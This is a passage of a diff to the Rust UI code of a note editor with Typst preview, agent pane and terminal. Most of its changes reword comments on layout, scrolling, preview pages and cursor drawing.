-        // Clamped to the pages at the next layout.
+        // The next layout clamps the offset to the pages.
         self.preview_scroll = (self.preview_scroll + lines * self.line_px()).max(0.0);
     }
 
-    /// The place on a page of the preview that a point in the window is
-    /// at, if it is on one: in the page's own points, whatever size the
-    /// page is drawn at.
+    /// Returns the preview page target under a window point, in page points at
+    /// any drawn size.
     fn page_at(&self, x: f32, y: f32) -> Option<Target> {
         let on = |place: &&PagePlace| {
             let seen = place.seen;
@@ -1353,38 +1327,35 @@ impl Ui {
         ))
     }
 
-    /// Ask where in the note what is at a place on a page of its preview
-    /// was written (the place as [`Target::Page`] has it). The answer is
-    /// not waited for: it is taken ([`Self::take_written`]) once it has
-    /// been found, which the window is woken for.
+    /// Requests the source position of a point on a preview page, as in
+    /// [`Target::Page`]. The result arrives later through
+    /// [`Self::take_written`], and the window wakes for it.
     pub fn find_written(&self, page: usize, x: i32, y: i32) {
         let points = |thousandths: i32| thousandths as f32 / 1000.0;
         self.renderer
             .find_written(&self.preview_path, page, points(x), points(y));
     }
 
-    /// Where what was last asked after was written, once: the note, and
-    /// how many bytes into its text. Nothing, if that is not yet known, or
-    /// nothing of the note's own was there.
+    /// Returns the source position of the last request once: note path and byte
+    /// offset. Returns `None` if it is not known yet or not in the note.
     pub fn take_written(&self) -> Option<(String, usize)> {
         let written = self.renderer.take_written()?;
         Some((written.path, written.byte))
     }
 
-    /// Say that the cursor has been put where a click on a page was
-    /// written. The pages are then not moved to follow it there: what was
-    /// clicked on stays where it was clicked.
+    /// Records that the cursor is at the source of a page click, so the pages
+    /// do not follow it.
     pub fn hold_preview(&mut self, cursor: usize) {
         self.preview_held = Some(cursor);
     }
 
-    /// Say whether a Typst package that is not on the machine is fetched,
-    /// as the settings have it.
+    /// Sets whether the renderer fetches Typst packages that are not on the
+    /// device.
     pub fn set_fetching(&self, on: bool) {
         self.renderer.set_fetching(on);
     }
 
-    /// Notify the workspace when the PDF export finishes.
+    /// Starts the PDF export and notifies the workspace when it finishes.
     pub fn export(&self, export: folio_app::Export) {
         let (path, text, file) = (
             export.path.clone(),
@@ -1395,23 +1366,23 @@ impl Ui {
             .export(&path, text, file, move |written| export.done(written));
     }
 
-    /// Wait for everything asked of the renderer so far, for drawing a
-    /// frame that must be complete.
+    /// Waits for all renderer requests so far, up to `limit`, for a complete
+    /// frame.
     pub fn wait_for_pictures(&self, limit: Duration) {
         self.renderer.wait_idle(limit);
     }
 
-    /// Goes up each time the renderer has made something new to show.
+    /// Returns a counter that increases with each new renderer output.
     pub fn pictures_made(&self) -> u64 {
         self.renderer.generation()
     }
 
-    /// Lay out a frame with every picture it calls for in place, waiting for
-    /// them to be made. For frames drawn once, such as a screenshot.
+    /// Lays out a frame and waits until all its pictures exist. Use it for
+    /// frames drawn once, such as a screenshot.
     pub fn layout_complete(&mut self, fonts: &mut FontSystem, view: &mut View<'_>) {
         let mut seen = None;
-        // A picture arriving can call for another (a page of a preview once
-        // the preview is compiled), so go round until nothing new comes.
+        // A new picture can need another, such as a preview page after
+        // compilation, so repeat until nothing new arrives.
         for _ in 0..12 {
             self.layout(fonts, view);
             self.wait_for_pictures(Duration::from_secs(60));
@@ -1423,15 +1394,15 @@ impl Ui {
         }
     }
 
-    /// Lay out a frame. Scrolls just enough to keep the cursor on screen.
+    /// Lays out a frame. Scrolls only enough to keep the cursor on screen.
     pub fn layout(&mut self, fonts: &mut FontSystem, view: &mut View<'_>) {
-        // The typeface and size the note is to be shown in.
+        // Select the font family and size of the note.
         let font = if view.font.is_empty() {
             FONT_FAMILY
         } else {
             view.font
         };
-        // The colours it is to be shown in.
+        // Select the theme colours of the note.
         if self.colours != *view.theme {
             self.colours = view.theme.clone();
             self.theme = Theme::of(&self.colours);
@@ -1449,7 +1420,8 @@ impl Ui {
         let line_px = self.line_px();
         let status_height = self.bar_height();
         self.tab_bar_height = match (self.chrome, view.tabs.len()) {
-            // The window's own bar is always there, and the tabs are on it.
+            // With its own title bar, the window always shows the bar, and the
+            // tabs are on it.
             (Some(_), _) => (self.bar_height() + 4.0 * self.scale).round(),
             (None, 2..) => self.bar_height(),
             (None, _) => 0.0,
@@ -1459,17 +1431,15 @@ impl Ui {
             None => 0.0,
         };
 
-        // The conversation with an agent has the right-hand side of the
-        // window, where there is room for it beside the note.
+        // The agent conversation takes the right side of the window if there is
+        // room beside the note.
         let free = self.width - self.side_width;
         self.agent_width = match view.agent {
             Some(_) if free >= 520.0 * self.scale => (free * 0.4)
                 .clamp(300.0 * self.scale, 520.0 * self.scale)
                 .round(),
-            // A window too narrow for both: while the conversation has the
-            // keys, or is asking something, it has the room, so that what
-            // is typed and what is asked can be seen. The note has it back
-            // when the keys go back to the note.
+            // In a narrow window, the conversation takes all the room while it
+            // has the keys or asks a question.
             Some(talk) if talk.focused || talk.asking.is_some() => free.max(0.0).round(),
             _ => 0.0,
         };
@@ -1479,8 +1449,8 @@ impl Ui {
         let beside = free - self.agent_width;
         let two = view.other.is_some() && beside >= 2.0 * NARROWEST_PANE * self.scale;
 
-        // A Typst note shares the window with its typeset pages, unless an
-        // agent has that side of it, or a second pane.
+        // A Typst note shares the window with its pages, unless an agent has
+        // that side or a second pane exists.
         let typst_note = view.path.ends_with(".typ");
         let pages = typst_note && view.preview && self.agent_width == 0.0 && view.other.is_none();
         self.preview_width = if pages && beside >= 480.0 * self.scale {
@@ -1493,13 +1463,12 @@ impl Ui {
         self.numbers = view.numbers;
         self.running = view.running.map(str::to_owned);
         self.body_top = (self.tab_bar_height + pad * 0.8).round();
-        // A terminal has the foot of the window, under the note and under
-        // whatever is beside the note.
+        // The terminal pane spans the full width at the bottom of the window.
         let below = status_height + self.place_terminal(view.terminal, status_height);
         self.body_height = (self.height - self.body_top - below).max(line_px);
 
-        // Everything below is drawn afresh, by each pane in its turn and
-        // then by what is around them.
+        // Rebuild all items below: each pane in turn, and the items around the
+        // panes after them.
         self.quads.clear();
         self.rounds.clear();
         self.images.clear();
@@ -1510,8 +1479,8 @@ impl Ui {
         self.float_text.clear();
         self.gliding = false;
         self.typing_at = None;
-        // What there is to say of pages of output is said afresh too: the
-        // notes in the panes, and every page in them, in view or not.
+        // Rebuild the page-of-output state: the notes in the panes and all
+        // their pages, visible or not.
         self.in_output = view.in_output;
         self.pages = web::Frame {
             covered: !matches!(view.overlay, Overlay::None),
@@ -1539,17 +1508,17 @@ impl Ui {
             moment: self.frame_time(),
             below,
         };
-        // Skip spelling marks on the word being edited.
+        // Skip spelling marks on the word under edit in Insert mode.
         let typing = (view.editor.mode() == Mode::Insert).then(|| view.editor.line_col());
 
-        // The note's room: what the side panel, the conversation and the
-        // pages leave.
+        // The note area is the room that the side panel, the conversation and
+        // the pages leave.
         let (from, to) = (
             self.side_width,
             self.width - self.agent_width - self.preview_width,
         );
-        // What is kept of each pane stays with its side of the window when
-        // the keys go from one to the other.
+        // Kept pane state stays with its side of the window when the keys move
+        // to the other pane.
         let keys_right = (view.other.as_ref().filter(|_| two)).map(|other| other.left);
         if let (Some(was), Some(is), Some(other)) =
             (self.keys_right, keys_right, self.other.as_mut())
@@ -1560,7 +1529,7 @@ impl Ui {
         self.keys_right = keys_right;
         match view.other.as_mut().filter(|_| two) {
             Some(other) => {
-                // Halves, with a hairline between them.
+                // Split the room into halves with a hairline between them.
                 let hair = self.scale.round().max(1.0);
                 let middle = ((from + to - hair) / 2.0).round();
                 let (left, right) = ((from, middle), (middle + hair, to));
@@ -1585,8 +1554,8 @@ impl Ui {
                     Beside::Note(editor) => {
                         self.lay_pane(fonts, editor, other.scroll_top, showing, shared)
                     }
-                    // The one note from its other place: the editor looks
-                    // from there while this pane is laid out, and back.
+                    // For one note in both panes, the editor switches to the
+                    // other pane view for its layout, and back.
                     Beside::Same(aside) => {
                         showing.typing = typing;
                         view.editor.swap_view(aside);
@@ -1596,8 +1565,8 @@ impl Ui {
                 }
                 std::mem::swap(&mut self.pane, &mut pane);
                 self.other = Some(pane);
-                // (As far down as the panes go: to the status line, or
-                // to the terminal's pane, which is under both.)
+                // The hairline reaches the foot of the panes: the status line,
+                // or the terminal pane below both.
                 self.quads.push(Quad {
                     x: middle,
                     y: self.tab_bar_height,
@@ -1608,7 +1577,7 @@ impl Ui {
                 (self.pane.left, self.pane.right) = mine;
             }
             None => {
-                // Preserve the surviving pane's scroll state.
+                // Keep the scroll state of the pane that remains.
                 if let Some(other) = self.other.take() {
                     let here = |pane: &Pane| {
                         pane.lift_of == view.path && pane.top_line == *view.scroll_top
@@ -1628,7 +1597,7 @@ impl Ui {
             outputs: (view.outputs, view.outputs_version),
             keys: true,
             typing: None,
-            // (To the right of the other pane, if that is to its left.)
+            // `side` is 1 if this pane is to the right of the other pane.
             side: usize::from(keys_right == Some(true)),
         };
         self.lay_pane(fonts, view.editor, view.scroll_top, showing, shared);
@@ -1653,6 +1622,7 @@ impl Ui {
             view.path,
             view.problem,
             (view.connected, view.agent.is_some_and(|talk| talk.focused)),
+            view.unsaved,
             pad,
             status_height,
         );
@@ -1675,8 +1645,8 @@ impl Ui {
             Overlay::Settings(page) => self.layout_settings(fonts, page, pad, status_height),
         }
         self.layout_preedit(fonts);
-        // What floats over the note, which a page of output cannot be
-        // under: suggestions, and what is being composed.
+        // Pages of output must not cover the items above the note: completions
+        // and input method text.
         let floats = self.float_quads.iter().chain(&self.ime_quads);
         (self.pages.floats)
             .extend(floats.map(|quad| [quad.x, quad.y, quad.x + quad.w, quad.y + quad.h]));
@@ -1705,7 +1675,7 @@ impl Ui {
             .rsplit_once('/')
             .map_or(String::new(), |(folder, _)| folder.to_owned());
 
-        // Line numbers get a margin as wide as the last line's number.
+        // The line number margin is as wide as the number of the last line.
         let digits = written_lines(editor.rope()).to_string().len().max(3) as f32;
         let gutter = match self.numbers {
             Numbers::Off => 0.0,
@@ -1736,8 +1706,8 @@ impl Ui {
             self.pane.top_line = rope.char_to_line(pos.min(rope.len_chars()));
             *scroll_top = self.pane.top_line;
         }
-        // Another note, or this one somewhere else, starts at the top of a
-        // line and stays where it is put.
+        // Another note, or a jump in this note, starts at the top of a line and
+        // clears the scroll state.
         if self.pane.lift_of != showing.path || self.pane.top_line != *scroll_top {
             self.pane.lift_of = showing.path.to_owned();
             (self.pane.lift, self.pane.wheel, self.pane.adrift) = (0.0, 0.0, None);
@@ -1753,13 +1723,8 @@ impl Ui {
             outputs: showing.outputs,
         };
 
-        // The cursor's line put at the top, the middle or the foot of the
-        // view. It is put at the top, and the view then taken up the note
-        // by as much room as is wanted above it: measured, since a line may
-        // be several rows tall, or have a picture in it. The view ends on
-        // the start of a line, as it does in Vim.
-        // (By so many lines is the wheel's way, and was added to what the
-        // wheel has asked for. And it is asked of the pane with the keys.)
+        // For a top, middle or bottom request, the view shifts up from the
+        // cursor line by the measured room above.
         let asked = match keys {
             true => self.pending_scroll.take(),
             false => None,
@@ -1779,9 +1744,8 @@ impl Ui {
             };
             if above >= 1.0 {
                 self.shift(fonts, editor, shown, -above.floor());
-                // Part of a line showing at the top: in the middle, the
-                // whole of that line is shown; at the foot, none of it, or
-                // the cursor's line would be cut off.
+                // With a partial top line, middle shows the whole line and
+                // bottom hides it, so the cursor line stays whole.
                 if self.pane.lift > 0.0 && asked == Some(Scroll::Bottom) {
                     self.pane.top_line = (self.pane.top_line + 1).min(cursor_line);
                 }
@@ -1789,8 +1753,8 @@ impl Ui {
             }
         }
 
-        // What the wheel asked for: all of it at once, or a part of it in
-        // each frame. The cursor is taken along.
+        // Apply the wheel distance at once, or part of it each frame, and move
+        // the cursor with the view.
         if self.pane.wheel.abs() >= 0.5 {
             let step = match glides {
                 true => ease(self.pane.wheel, moment),
@@ -1798,7 +1762,7 @@ impl Ui {
             };
             let moved = self.shift(fonts, editor, shown, step);
             self.pane.wheel -= step;
-            // At either end of the note there is no further to go.
+            // At either end of the note, clear the rest of the wheel distance.
             if (moved - step).abs() > 0.5 {
                 self.pane.wheel = 0.0;
             }
@@ -1807,9 +1771,8 @@ impl Ui {
             self.pane.wheel = 0.0;
         }
 
-        // Then just far enough for the cursor to be in view, and no
-        // further: to the pixel, not to the line, since a line with a
-        // picture in it can be most of the window tall.
+        // Scroll as far as the cursor needs, by pixels and not lines, because a
+        // picture line can fill the window.
         let (cursor_line, cursor_col) = editor.line_col();
         let cursor_byte = byte_offset(editor.rope(), cursor_line, cursor_col);
         let mut following = false;
@@ -1818,7 +1781,7 @@ impl Ui {
             let mut straight = !glides;
             for _ in 0..rows + 4 {
                 match self.out_of_view(fonts, editor, shown, cursor_line, cursor_byte) {
-                    // Not among the lines laid out: straight to where it is.
+                    // The cursor line is not laid out, so jump straight to it.
                     None => {
                         self.pane.top_line = match cursor_line < self.pane.top_line {
                             true => cursor_line,
@@ -1839,23 +1802,23 @@ impl Ui {
                     Some(far) => {
                         let step = ease(far, moment);
                         let moved = self.shift(fonts, editor, shown, step);
-                        // (Still on the way only if this was some of the
-                        // way: where there is no further to go, the view
-                        // is where it will be.)
+                        // The view still moves only if this step was partial
+                        // and moved it.
                         following = (far - step).abs() >= 0.5 && moved.abs() >= 0.01;
                         break;
                     }
                 }
             }
         }
-        // (Either pane on its way somewhere wants the next frame.)
+        // A pane in motion needs the next frame.
         self.gliding |= glides && (following || self.pane.wheel.abs() >= 0.5);
         self.build(fonts, editor, shown);
         let caret = self
             .row_of(cursor_line)
             .and_then(|row| self.caret(row, cursor_byte));
         *scroll_top = self.pane.top_line;
-        // Page motions count fully visible document lines. A wrapped line or an image can occupy several rows.
+        // Page motions count fully visible document lines. A wrapped line or an
+        // image can occupy several rows.
         let foot = self.pane.lift + self.body_height + 0.5;
         let mut whole: Vec<(usize, f32)> = Vec::new();
         for run in self.pane.body.layout_runs() {
@@ -1863,7 +1826,7 @@ impl Ui {
             match (self.line_of(run.line_i), whole.last_mut()) {
                 (Some(line), Some((last, to))) if *last == line => *to = end,
                 (Some(line), _) => whole.push((line, end)),
-                // (A row under a line goes with that line.)
+                // A row below a line belongs to that line.
                 (None, Some((_, to))) => *to = end,
                 (None, None) => {}
             }
@@ -1874,14 +1837,14 @@ impl Ui {
         let (left, top) = (self.pane.body_left, self.text_top());
         let visual = keys && matches!(editor.mode(), Mode::Visual | Mode::VisualLine);
 
-        // A faint band on the cursor's line, where the keys are.
+        // Draw a faint band on the cursor line of the pane with the keys.
         if keys
             && !visual
             && let Some(caret) = caret
         {
-            // (Not so far to the left as the line's number is.)
+            // The band starts to the right of the line number.
             let margin = (8.0 * self.scale).round();
-            // All of the line, where it is on several rows.
+            // Cover all rows of a wrapped line.
             let row = self.row_of(cursor_line);
             let rows_of_it = (self.pane.body.layout_runs()).filter(|run| Some(run.line_i) == row);
             let (from, to) =
@@ -1903,23 +1866,22 @@ impl Ui {
         self.decorate();
         self.place_pages(showing.path, keys);
 
-        // What floats over the note: suggestions for what is being typed.
-        // (The picture of a piece being edited does not float: it has room
-        // of its own, made when the text was laid out.)
+        // Completions float over the note, but the picture of an edited piece
+        // has its own row in the text.
         if keys {
             let floats = !shared.covered && editor.prompt().is_none();
             self.layout_completion(fonts, shared.completion.filter(|_| floats), editor);
         }
 
-        // Misspelled words are marked, but not the one still being typed.
+        // Mark misspelled words, except the word under edit.
         if let Some(speller) = shared.spelling.filter(|_| !typst_note) {
             let typing = match keys {
                 true => {
                     let row = self.row_of(cursor_line).unwrap_or(0);
                     (editor.mode() == Mode::Insert).then_some((row, cursor_byte))
                 }
-                // (In the other pane the line is as it reads, not as it
-                // is written: the same place in it.)
+                // In the other pane the line shows rendered, so convert the
+                // column to a display position.
                 false => showing.typing.and_then(|(line, column)| {
                     let row = self.row_of(line)?;
                     Some((row, self.display_byte(row, column)))
@@ -1940,12 +1902,12 @@ impl Ui {
         if let Some((start, end)) = editor.selection().filter(|_| keys) {
             self.range_quads(editor.rope(), start, end, self.theme.selection, true);
         }
-        // (The boxes of tasks are over what is selected, not hidden by it.)
+        // Task boxes go above the selection, so it does not hide them.
         self.quads.append(&mut self.late_quads);
 
         self.pane.cursor_glyph = None;
-        // The pane without the keys has a hollow cursor, to say where it
-        // is in its note without saying that what is typed goes there.
+        // The pane without the keys shows a hollow cursor, because typed text
+        // does not go there.
         if let (false, Some(caret)) = (keys, caret) {
             let wide = caret.glyph_width.unwrap_or(ADVANCE_EM * self.font_px());
             let (x, y) = (left + caret.x, top + caret.top + caret.height * 0.1);
@@ -1960,7 +1922,7 @@ impl Ui {
                 edge(x + wide - line, y, line, tall),
             ]);
         }
-        // (While the keys are an agent's, the note has no cursor to show.)
+        // The note shows no cursor while an agent has the keys.
         if let Some(caret) = caret
             && keys
             && editor.prompt().is_none()
@@ -1974,8 +1936,8 @@ impl Ui {
                 (true, None) => ADVANCE_EM * self.font_px(),
                 (false, _) => (2.0 * self.scale).round(),
             };
-            // Under a block, the character is set again in the colour of
-            // text, whatever colour it was: as it was in every other way.
+            // Under a block cursor, draw the character again in the text
+            // colour, with its other attributes unchanged.
             let under = self.row_of(cursor_line).and_then(|row| {
                 let line = self.pane.body.lines.get(row)?;
                 let c = line.text().get(cursor_byte..)?.chars().next()?;
@@ -2032,8 +1994,8 @@ impl Ui {
         self.pane.held = editor.anchor(first).map(|first| (editor.revision(), first));
     }
 
-    /// What an input method is composing, where it will be typed: over
-    /// whatever is there, since it is not in the text yet.
+    /// Lays out the composition text of the input method at the input position,
+    /// over the note text.
     fn layout_preedit(&mut self, fonts: &mut FontSystem) {
         self.ime_quads.clear();
         self.ime_text.clear();
@@ -2048,7 +2010,7 @@ impl Ui {
         let line = styled_line(text, &attrs, &spans);
         set_lines(&mut buffer, fonts, metrics, None, Wrap::None, vec![line]);
         let wide = buffer.layout_runs().next().map_or(0.0, |run| run.line_w);
-        // (All of it in the window, however near the edge it is typed.)
+        // Keep all of the composition text inside the window.
         let x = at.x.min(self.width - wide).max(0.0).round();
         let edge = (2.0 * self.scale).round();
         self.ime_quads.push(Quad {
@@ -2058,7 +2020,7 @@ impl Ui {
             h: at.tall,
             color: self.theme.panel_selected,
         });
-        // A line under it marks it as not yet typed.
+        // An underline marks the text as not yet typed.
         self.ime_quads.push(Quad {
             x,
             y: at.y + at.tall - edge,
@@ -2070,7 +2032,7 @@ impl Ui {
         self.ime_text.push((buffer, Placed { x, y: at.y, clip }));
     }
 
-    /// Lay the note's text out from the line the view starts at.
+    /// Lays out the note text from the first line of the view.
     fn build(&mut self, fonts: &mut FontSystem, editor: &Editor, shown: Shown<'_>) {
         let Shown {
             rows,
@@ -2081,7 +2043,7 @@ impl Ui {
         self.build_body(fonts, editor, rows, path, rendered, outputs);
     }
 
-    /// Where each row of the body starts, down from the first.
+    /// Returns the top of each body row, relative to the first row.
     fn row_tops(&self) -> Vec<f32> {
         let mut tops: Vec<f32> = Vec::new();
         for run in self.pane.body.layout_runs() {
@@ -2092,13 +2054,13 @@ impl Ui {
         tops
     }
 
-    /// Move the view by so many pixels: down the note if more than nothing,
-    /// up it if less, and no further than the note goes. Returns how far it
-    /// moved.
+    /// Moves the view by `by` pixels, down if positive, within the note bounds.
+    /// Returns the distance moved.
     fn shift(&mut self, fonts: &mut FontSystem, editor: &Editor, shown: Shown<'_>, by: f32) -> f32 {
         let last = editor.rope().len_lines() - 1;
         self.pane.lift += by;
-        // What could not be moved, there being no more note.
+        // `short` holds the distance that the view cannot move past the note
+        // ends.
         let mut short = 0.0;
         for _ in 0..last + 8 {
             if self.pane.lift < 0.0 {
@@ -2107,8 +2069,7 @@ impl Ui {
                     self.pane.lift = 0.0;
                     break;
                 }
-                // Lay out from a screenful further up, to know how tall
-                // the lines above are.
+                // Lay out from one screen higher to measure the lines above.
                 let was = self.pane.top_line;
                 self.pane.top_line = was.saturating_sub(shown.rows.max(1));
                 self.build(fonts, editor, shown);
@@ -2123,8 +2084,7 @@ impl Ui {
                 continue;
             }
             self.build(fonts, editor, shown);
-            // The lines that are wholly above the top of the view now are
-            // passed.
+            // Skip the lines that are fully above the view top.
             let tops = self.row_tops();
             let (mut passed, mut height) = (0, 0.0);
             while self.pane.top_line + passed < last {
@@ -2142,9 +2102,8 @@ impl Ui {
                 self.pane.lift -= height;
                 continue;
             }
-            // The last line is not scrolled past: but where it is taller
-            // than the window (a long paragraph with nothing after it), the
-            // view goes down it as far as its end.
+            // Do not scroll past the last line, but a last line taller than the
+            // window scrolls to its end.
             if self.pane.top_line >= last {
                 let runs = self.pane.body.layout_runs();
                 let foot = runs
@@ -2162,11 +2121,9 @@ impl Ui {
         by - short
     }
 
-    /// How far the view has to move, in pixels down the note, for the
-    /// cursor to be in it: nothing if it is. If the cursor is in a piece
-    /// whose picture is under it, far enough for the picture too, where
-    /// there is room for both. Nothing can be said (`None`) if the cursor's
-    /// line is not among those laid out, or near them.
+    /// Returns the scroll distance, in pixels down, that brings the cursor into
+    /// view, or zero if visible. Returns `None` if the cursor line is not near
+    /// the laid-out lines.
     fn out_of_view(
         &mut self,
         fonts: &mut FontSystem,
@@ -2176,8 +2133,8 @@ impl Ui {
         cursor_byte: usize,
     ) -> Option<f32> {
         if cursor_line < self.pane.top_line {
-            // Above: lay out from the cursor's line, to see how far up
-            // from here it is.
+            // Above the view: lay out from the cursor line to measure its
+            // distance.
             let was = self.pane.top_line;
             if was - cursor_line > shown.rows {
                 return None;
@@ -2207,31 +2164,27 @@ impl Ui {
             let under = rows.map(|run| run.line_top + run.line_height);
             foot = under.fold(foot, f32::max);
         }
-        // (Never so far that the cursor's own row goes off the top.)
+        // The cursor row never goes off the top.
         let over = foot - (self.pane.lift + self.body_height);
         Some(over.min(caret.top - self.pane.lift).max(0.0))
     }
 
-    /// After the wheel has moved the view: keep the cursor on a line that
-    /// is wholly in it. Where there is no such line (one row is taller
-    /// than the window), the cursor is left, and the view with it.
+    /// Keeps the cursor on a line that is fully in view after a wheel scroll.
+    /// If one row is taller than the window, the cursor and the view stay.
     fn take_cursor_along(&mut self, fonts: &mut FontSystem, editor: &mut Editor, shown: Shown<'_>) {
         self.build(fonts, editor, shown);
         let (top, foot) = (
             self.pane.lift - 0.5,
             self.pane.lift + self.body_height + 0.5,
         );
-        // Each line of the note laid out, from the top of its first row to
-        // the foot of its last.
+        // `spans` holds each laid-out note line, from the top of its first row
+        // to the foot of its last row.
         let mut spans: Vec<(usize, f32, f32)> = Vec::new();
         for run in self.pane.body.layout_runs() {
             let end = run.line_top + run.line_height;
             let Some(line) = self.line_of(run.line_i) else {
-                // A row that is not a line of the note goes with the line
-                // it is under: the picture of the piece the cursor is in,
-                // which the view is held to as it is to the cursor's line,
-                // so that a line whose picture is out of sight is not one
-                // the cursor can be left on.
+                // A non-note row belongs to the line above, so the cursor never
+                // stays on a line with a hidden picture.
                 if let Some((_, _, foot)) = spans.last_mut() {
                     *foot = end;
                 }
@@ -2255,7 +2208,7 @@ impl Ui {
         }
     }
 
-    /// The row of the body that a line of the note is on.
+    /// Returns the body row of note line `line`.
     fn row_of(&self, line: usize) -> Option<usize> {
         let mut row = line.checked_sub(self.pane.top_line)?;
         for extra in &self.pane.extras {
@@ -2267,9 +2220,8 @@ impl Ui {
         Some(row)
     }
 
-    /// The line of the note that a row of the body shows: none for a row
-    /// that is not a line of the note (the room made under a piece being
-    /// edited, what code printed that is only shown).
+    /// Returns the note line of a body row, or `None` for an extra row: a room
+    /// or code output.
     fn line_of(&self, row: usize) -> Option<usize> {
         if self.pane.extras.binary_search(&row).is_ok() {
             return None;
@@ -2283,18 +2235,14 @@ impl Ui {
         Some(self.pane.top_line + row - before)
     }
 
-    /// The row of a line of the note, for a row of the body that may be one
-    /// that is not: such a row belongs to the line it is under.
+    /// Returns the row of the note line that a body row belongs to: extra rows
+    /// belong to the line above.
     fn line_row(&self, row: usize) -> Option<usize> {
         (0..=row).rev().find(|row| self.line_of(*row).is_some())
     }
 
-    /// Fill `body` with the document lines that may be visible.
-    ///
-    /// Markdown is shown rendered, except on the line being edited, which is
-    /// shown as written so that what is typed is what is there. A piece the
-    /// cursor is in (math, a picture, a block of Typst) is shown as written
-    /// too, with its picture in a row of its own just under it.
+    /// Fills `body` with the document lines that can be visible. Markdown shows
+    /// rendered, except the cursor line and the piece at the cursor.
     fn build_body(
         &mut self,
         fonts: &mut FontSystem,
@@ -2315,8 +2263,8 @@ impl Ui {
             rope.slice(line_start(rope, line)..line_end(rope, line))
                 .to_string()
         };
-        // Moving along a line changes what is shown only where the line has
-        // something the cursor can go into.
+        // Cursor motion along a line changes the body only if the line contains
+        // math or an image.
         let here = line_text(cursor_line);
         let inline = (here.contains('$') || here.contains("![")).then_some(cursor_col);
         let key = BodyKey {
@@ -2340,8 +2288,8 @@ impl Ui {
             return;
         }
 
-        // What block the first visible line is in (a code block, the front
-        // matter) depends on every line above it.
+        // The block of the first visible line depends on all lines above it, so
+        // cache it.
         let block = match &self.pane.block_at_top {
             Some((cached_path, revision, top, block))
                 if cached_path == path && *revision == key.revision && *top == first =>
@@ -2367,8 +2315,8 @@ impl Ui {
                 None,
             )
         } else {
-            // A piece has a picture once the renderer has made one; in a
-            // line of text it takes as many characters as it is wide.
+            // A piece with a picture takes as many characters in its line as
+            // its width needs.
             let cell = self.advance_em * font_px;
             let pictures = |typeset: &Typeset| {
                 let picture = self.picture_of(typeset)?;
@@ -2387,8 +2335,8 @@ impl Ui {
                     pictures: &pictures,
                     columns: Some(((self.pane.text_width / cell).floor() as usize).max(12)),
                 });
-                // Lines folded away into a picture take no room, so more
-                // lines fit than the height suggests.
+                // Lines collapsed into a picture take no room, so more lines
+                // fit.
                 let folded = shown
                     .lines
                     .iter()
@@ -2402,9 +2350,8 @@ impl Ui {
             }
         };
 
-        // One buffer line per document line, built directly, so that every
-        // document line (an empty last one included) has a row to draw the
-        // cursor on.
+        // Build one buffer line per document line, so each line, also an empty
+        // last line, has a cursor row.
         let family = self.font.clone();
         let attrs = Attrs::new().family(Family::Name(&family));
         let advance = self.advance_em;
@@ -2420,7 +2367,7 @@ impl Ui {
                 LineKind::Heading(_) => 1.08,
                 _ => 1.0,
             };
-            // The fences of front matter take little room once rendered.
+            // Rendered front matter fences take little room.
             let squeezed = hide && shown.kind == LineKind::FrontFence;
             if squeezed {
                 shown.text = " ".to_owned();
@@ -2436,10 +2383,10 @@ impl Ui {
                 (false, false) => None,
             };
             match shown.kind {
-                // A line folded into the picture above it.
+                // A collapsed line belongs to the picture above it.
                 LineKind::Collapsed => metrics = Some(Metrics::new(1.0, 1.0)),
-                // The picture's line is as tall as the picture, less what
-                // the folded lines after it add.
+                // The picture line is as tall as the picture, minus the height
+                // of the collapsed lines after it.
                 LineKind::Picture { collapsed } => {
                     let picture = shown
                         .embeds
@@ -2449,7 +2396,7 @@ impl Ui {
                     let room = height + (line_px * 0.6).round() - collapsed as f32;
                     metrics = Some(Metrics::new(font_px, room.max(1.0)));
                 }
-                // Math within the line may stand taller than the text.
+                // Inline math can be taller than the text.
                 _ => {
                     let (above, below) = (ascent * scale, descent * scale);
                     let mut over = 0.0f32;
@@ -2486,12 +2433,8 @@ impl Ui {
                 }
                 styles.add_span(span.range.clone(), &style);
             }
-            // In a table, a character that is counted as two columns wide is
-            // set at the size at which it is two columns wide. The
-            // characters of Chinese, Japanese and Korean, and the pictures
-            // that are characters, come from other typefaces, which make
-            // them as wide as they please: a row with any in it was out of
-            // line with the rows above and below.
+            // In a table, set each two-column character at the size that makes
+            // it exactly two columns wide.
             let table = shown.kind == LineKind::Table;
             if table {
                 let two = 2.0 * advance * font_px * scale;
@@ -2509,16 +2452,8 @@ impl Ui {
                     styles.add_span(at..at + c.len_utf8(), &was.as_attrs().metrics(fitted));
                 }
             }
-            // The room left for a picture within the line is a whole number
-            // of characters; narrow the last of them so that it is exactly
-            // as wide as the picture. (Not in a table, where the room is
-            // part of a column, and columns are whole characters wide.)
-            //
-            // The room is written as spaces, and a line may be broken at any
-            // space: half a picture's room at the end of one row and half
-            // at the start of the next. So it is laid out as letters that
-            // are not seen, which are kept together as a word is, and go
-            // on to the next row whole when there is not room for them.
+            // Picture room is invisible unbreakable characters, with the last
+            // one narrowed to the exact picture width, except in tables.
             let mut text = shown.text.clone();
             if !matches!(shown.kind, LineKind::Picture { .. }) {
                 let cell = advance * font_px * scale;
@@ -2554,13 +2489,12 @@ impl Ui {
             ));
         }
 
-        // Rows that are not lines of the note, each lot with the row it
-        // goes in before, and whether it is the room; and the page of
-        // output that the last of them is the room of, if it is of one.
+        // `Added` holds extra rows with the row they precede, a room flag, and
+        // an optional page of output.
         type Added = (usize, bool, Vec<Row>, Option<(String, u64)>);
         let mut added: Vec<Added> = Vec::new();
 
-        // What code printed that is only shown goes under its block.
+        // Code output that is only shown goes under its block.
         for output in outputs {
             let under = output.after.checked_sub(first);
             let Some(under) = under.filter(|row| *row < lines.len()) else {
@@ -2589,9 +2523,8 @@ impl Ui {
                 let buffer = BufferLine::new(" ", LineEnding::Lf, styles, Shaping::Advanced);
                 under_block.push((picture_line(piece), buffer));
             }
-            // A page of what it showed is under all that, in a room as
-            // tall as the page has said it is: what shows the page puts it
-            // there, and it is not drawn here.
+            // A page of output gets a room row of its reported height, and the
+            // web view draws the page there.
             if let Some((page, _)) = &output.page {
                 let said = self.page_heights.get(&(page.clone(), self.pane.side));
                 let room = web::room_height(said.copied(), self.scale, self.body_height, line_px);
@@ -2603,21 +2536,16 @@ impl Ui {
             added.push((under + 1, false, under_block, output.page.clone()));
         }
 
-        // The piece the cursor is in is shown as written, so its picture
-        // gets a row of its own right under it: in the flow of the text,
-        // where it covers nothing.
+        // The picture of the piece at the cursor gets its own row below the
+        // piece, where it covers no text.
         self.pane.room = None;
         if let Some((typeset, first_line, last_line)) = under_cursor
             && let Some(above) = last_line
                 .checked_sub(first)
                 .filter(|row| *row < lines.len())
         {
-            // Which piece this is, for showing its last picture while the
